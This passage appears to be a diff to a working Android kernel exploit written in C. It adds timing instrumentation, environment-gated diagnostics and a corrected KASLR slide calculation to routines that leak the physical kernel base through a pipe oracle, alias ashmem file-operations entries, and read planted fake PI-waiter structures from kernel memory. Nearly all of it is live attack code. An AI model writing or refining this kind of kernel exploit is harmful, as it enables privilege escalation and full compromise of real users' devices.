       pr_info("p0 physical slot=%zu write attempt=%d/%d delay=%d nfds=%d "
               "pad=%d\n",
               slot, attempt, attempts, delay, slide_route_nfds,
@@ -2231,8 +2514,8 @@ static int slide_trigger_physical_slot(size_t slot) {
     }
   }
 
-  pr_error("p0 physical slot=%zu write window failed after %d attempt(s)\n",
-           slot, attempts);
+  pr_warning("p0 physical slot=%zu write window failed after %d attempt(s)\n",
+             slot, attempts);
   return 0;
 }
 
@@ -2258,6 +2541,12 @@ static int app_trigger_fops_slide_slot(size_t slot) {
   if (!select_slide_payload_index(slot)) {
     return 0;
   }
+  pr_info("probe32 stage=fops-route-start slot=%zu since_oracle_done_us=%llu\n",
+          slot,
+          t_p0_oracle_done_ns
+              ? (unsigned long long)(t_probe32_now_us() -
+                                     t_p0_oracle_done_ns / 1000ULL)
+              : (uint64_t)-1);
   int delay = 0;
 #if defined(APP_S928_STABLE_RACE) && APP_S928_STABLE_RACE
   int forced_delay = slide_s928_fops_delay_override(&delay);
@@ -2338,7 +2627,7 @@ int app_trigger_fops_slide_route(void) {
   };
 #if defined(APP_CLOSED_FOPS_ROUTE) && APP_CLOSED_FOPS_ROUTE
   slide_oracle_parent = fake_fops;
-  slide_oracle_target = data_addr(ASHMEM_MISC_FOPS);
+  slide_oracle_target = data_addr(ASHMEM_MISC_FOPS + rmg_fops_target_delta);
 #else
   if (!select_slide_payload_index(0)) {
     return 0;
@@ -2398,6 +2687,8 @@ int app_trigger_fops_slide_route(void) {
 
 static int slide_leak_physical_base(void) {
   size_t started = gettime_ns();
+  t_p0_oracle_entry_ns = started;
+  t_p0_oracle_done_ns = 0;
 #if defined(APP_S928_STABLE_RACE) && APP_S928_STABLE_RACE
   uint64_t tracefs_base = 0;
   int tracefs_known = slide_tracefs_resolve_base(&tracefs_base);
@@ -2419,6 +2710,17 @@ static int slide_leak_physical_base(void) {
     pr_error("p0 physical pipe preparation failed\n");
     return 0;
   }
+  /* L0: classify the freshly prepared oracle page through both channels,
+   * even if the fops alias loop below is never reached. Read-only. */
+#if defined(APP_FOPS_PROBE_DIAG) && APP_FOPS_PROBE_DIAG
+  if (getenv("RMS_ANCHOR")) {
+    int anchor_fd = open_ashmem_device();
+    if (anchor_fd >= 0) {
+      phys_base_anchor_probe(anchor_fd);
+      close(anchor_fd);
+    }
+  }
+#endif
 #if defined(APP_REQUIRE_FRESH_P0_SESSION) && APP_REQUIRE_FRESH_P0_SESSION
 #ifdef APP_SLIDE_FRESH_PAGE_ATTEMPTS
   const int fresh_page_attempts = APP_SLIDE_FRESH_PAGE_ATTEMPTS;
@@ -2463,14 +2765,21 @@ static int slide_leak_physical_base(void) {
 #endif
       continue;
     }
+    pr_info("probe32 stage=gate-slot-start since_oracle_us=%llu\n",
+            (unsigned long long)(t_probe32_now_us() -
+                                 t_p0_oracle_entry_ns / 1000ULL));
     if (!slide_trigger_physical_slot(P0_ORACLE_GATE_SLOT)) {
-      pr_error("p0 physical pipe gate trigger failed fresh=%d/%d\n",
-               fresh_attempt, fresh_page_attempts);
+      pr_warning("p0 physical pipe gate trigger failed fresh=%d/%d\n",
+                 fresh_attempt, fresh_page_attempts);
       fresh_attempt++;
       refresh_oracle = 1;
       continue;
     }
     int gate_result = verify_p0_pipe_oracle_gate();
+    pr_info("probe32 stage=gate-verify result=%d since_oracle_us=%llu\n",
+            gate_result,
+            (unsigned long long)(t_probe32_now_us() -
+                                 t_p0_oracle_entry_ns / 1000ULL));
     pr_info("p0 fresh page result=%d attempt=%d/%d\n",
             gate_result, fresh_attempt, fresh_page_attempts);
     if (getenv("P0_ORACLE_GATE_DIAG")) {
@@ -2493,11 +2802,29 @@ static int slide_leak_physical_base(void) {
       slide_restore_physical_oracle();
       return 0;
     }
+    pr_info("probe32 stage=probe-slot-start since_oracle_us=%llu\n",
+            (unsigned long long)(t_probe32_now_us() -
+                                 t_p0_oracle_entry_ns / 1000ULL));
     if (!slide_trigger_physical_slot(P0_ORACLE_PROBE_SLOT)) {
       slide_restore_physical_oracle();
       return 0;
     }
+    pr_info("probe32 stage=probe-slot-return since_oracle_us=%llu\n",
+            (unsigned long long)(t_probe32_now_us() -
+                                 t_p0_oracle_entry_ns / 1000ULL));
+    if (getenv("P0_PROBE_ONLY")) {
+      pr_info("p0 probe only armed; sleeping 8s to test probe survivability\n");
+      sleep(8);
+      pr_info("p0 probe only survived probe gate_page=%016zx probe_page=%016zx\n",
+              p0_gate_page_struct, p0_probe_page_struct);
+      slide_restore_physical_oracle();
+      return 0;
+    }
     uintptr_t offset = scan_p0_pipe_oracle();
+    pr_info("probe32 stage=scan offset=%016zx since_oracle_us=%llu\n",
+            offset,
+            (unsigned long long)(t_probe32_now_us() -
+                                 t_p0_oracle_entry_ns / 1000ULL));
     if (offset == (uintptr_t)-1) {
       slide_restore_physical_oracle();
       return 0;
@@ -2512,7 +2839,13 @@ static int slide_leak_physical_base(void) {
       return 0;
     }
     uintptr_t source_offset = offset;
-    offset = P0_ORACLE_PROBE_OFFSET - source_offset;
+    /* probe42: the fingerprint row field is the *actual* slide s, and the
+     * fixed probe page then holds Image[P0_ORACLE_PROBE_OFFSET - s].  So the
+     * physical image base is P0_KERNEL_PHYS_LOAD + s: the slide is the row
+     * value itself, not (probe - s).  The old subtraction shifted every
+     * alias/canonical address by (probe - 2*s), which is why every data
+     * alias landed on an unrelated zero page. */
+    offset = source_offset;
     pr_info("p0 fingerprint inverse source_offset=%08zx probe=%08llx "
             "runtime_slide=%08zx\n",
             source_offset, (unsigned long long)P0_ORACLE_PROBE_OFFSET,
@@ -2521,6 +2854,10 @@ static int slide_leak_physical_base(void) {
     if (!slide_restore_physical_oracle()) {
       return 0;
     }
+    t_p0_oracle_done_ns = gettime_ns();
+    pr_info("probe32 stage=oracle-done since_oracle_us=%llu\n",
+            (unsigned long long)(t_probe32_now_us() -
+                                 t_p0_oracle_entry_ns / 1000ULL));
     slide_p0_session_fresh = 1;
     size_t elapsed_ms = (size_t)((gettime_ns() - started) / 1000000ULL);
     pr_success("p0 physical elapsed_ms=%zu fresh=%d/%d\n",
@@ -2778,6 +3115,22 @@ int run_p0_pipe_oracle_diagnostic(int fd) {
           slide_oracle_target, (unsigned long long)original_target);
   dump_p0_oracle_words(fd, "target-before", target_start, 20);
   dump_p0_oracle_words(fd, "parent-before", parent_start, 8);
+  {
+    /* Pre-trigger readback of the planted fake waiter: verify the
+     * rb/pi tree parent/child/lock/task actually landed on readable,
+     * controlled nodes before the PI reorder runs. */
+    uintptr_t w = fake_w0;
+    pr_info("gate-waiter rb-readback w=%016zx tree(pc=%016zx r=%016zx l=%016zx) "
+            "pi(pc=%016zx r=%016zx l=%016zx) task=%016zx lock=%016zx "
+            "wake=%08x prio=%08x\n",
+            w,
+            kernel_read64(fd, w + 0x00), kernel_read64(fd, w + 0x08),
+            kernel_read64(fd, w + 0x10), kernel_read64(fd, w + 0x18),
+            kernel_read64(fd, w + 0x20), kernel_read64(fd, w + 0x28),
+            kernel_read64(fd, w + 0x30), kernel_read64(fd, w + 0x38),
+            (uint32_t)kernel_read64(fd, w + 0x40),
+            (uint32_t)kernel_read64(fd, w + 0x44));
+  }
   if (!slide_trigger_physical_state()) {
     pr_error("p0 diagnostic gate trigger failed\n");
     return 0;
